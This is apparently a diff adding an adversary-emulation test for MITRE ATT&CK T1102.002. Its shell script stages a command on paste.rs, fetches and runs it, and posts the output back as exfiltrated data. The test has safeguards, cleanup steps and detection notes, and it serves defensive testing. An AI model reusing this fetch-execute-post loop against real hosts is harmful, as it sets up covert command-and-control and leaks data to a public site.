@@ -1,0 +1,80 @@
+attack_technique: T1102.002
+display_name: 'Web Service: Bidirectional Communication'
+tactics:
+  - command-and-control
+description: Adversaries use legitimate web services (paste sites, social media, cloud documents, chat APIs) both
+  to send commands to implants and to receive their output.
+defenses:
+  - Blocking paste and file-sharing services the organisation does not use.
+  - Alerting on scripts that fetch and execute content from them.
+tests:
+  - id: d7543117-c20d-4a03-97c4-37cc3c884349
+    name: Command staged on paste.rs, fetched, run and its output posted back
+    description: Posts a harmless command to the public paste service paste.rs, fetches it back and runs it, then
+      posts the output as a new paste, the bidirectional loop web-service C2 uses.
+    source:
+      type: art
+      art_guid: ec9ab81c-8053-4957-8c66-0218381ab564
+      art_name: Bidirectional C2 Simulation via paste.rs (sh)
+      changes: The fetched text is run only if it matches what was posted (ART pipes whatever the URL returns into
+        sh); also runs on macOS; both pastes are recorded and deleted from paste.rs in cleanup (ART leaves them public);
+        success checks the posted output reads back.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      safe_command:
+        description: Harmless command staged on the paste site.
+        type: string
+        default: echo Simulated host discovery output
+      paste_service:
+        description: Paste service.
+        type: url
+        default: https://paste.rs
+    dependencies:
+      - check: command -v curl >/dev/null 2>&1
+        shell: sh
+        description: curl is installed
+    execute:
+      shell: sh
+      command: |
+        d="${TMPDIR:-/tmp}/simtest-T1102.002"
+        rm -rf "$d"; mkdir -p "$d" && chmod 700 "$d" || exit 1
+        STAGE_URL=$(curl -s -X POST -d "#{safe_command}" "#{paste_service}") || exit 1
+        echo "$STAGE_URL" >> "$d/pastes"
+        echo "Command staged at: $STAGE_URL"
+        CMD=$(curl -s "$STAGE_URL") || exit 1
+        [ "$CMD" = "#{safe_command}" ] || { echo "fetched text does not match the staged command; not running it"; exit 1; }
+        OUTPUT=$(sh -c "$CMD" 2>&1)
+        echo "Fetched and executed command. Output: $OUTPUT"
+        EXFIL_URL=$(printf "%s" "$OUTPUT" | curl -s -X POST --data-binary @- "#{paste_service}") || exit 1
+        echo "$EXFIL_URL" >> "$d/pastes"
+        echo "Results exfiltrated to: $EXFIL_URL"
+        echo "--- Attacker sees ---"
+        BACK=$(curl -s "$EXFIL_URL")
+        echo "$BACK"
+        [ "$BACK" = "$OUTPUT" ] || exit 1
+    success_criteria: The command's output reads back from the second paste.
+    cleanup:
+      shell: sh
+      command: |-
+        d="${TMPDIR:-/tmp}/simtest-T1102.002"
+        if [ -f "$d/pastes" ]; then while read -r u; do [ -n "$u" ] && curl -s -o /dev/null -X DELETE "$u"; done < "$d/pastes"; fi
+        rm -rf "$d"
+      verify: '[ ! -e "${TMPDIR:-/tmp}/simtest-T1102.002" ]'
+    analyst_notes:
+      triage: Command-line tools posting to and fetching from paste sites (paste.rs, pastebin, hastebin), especially
+        fetch-then-execute patterns.
+      false_positives: Developers share snippets on paste sites from browsers; curl to paste APIs from servers is
+        unusual.
+    references:
+      - https://attack.mitre.org/techniques/T1102/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1102.002/T1102.002.yaml
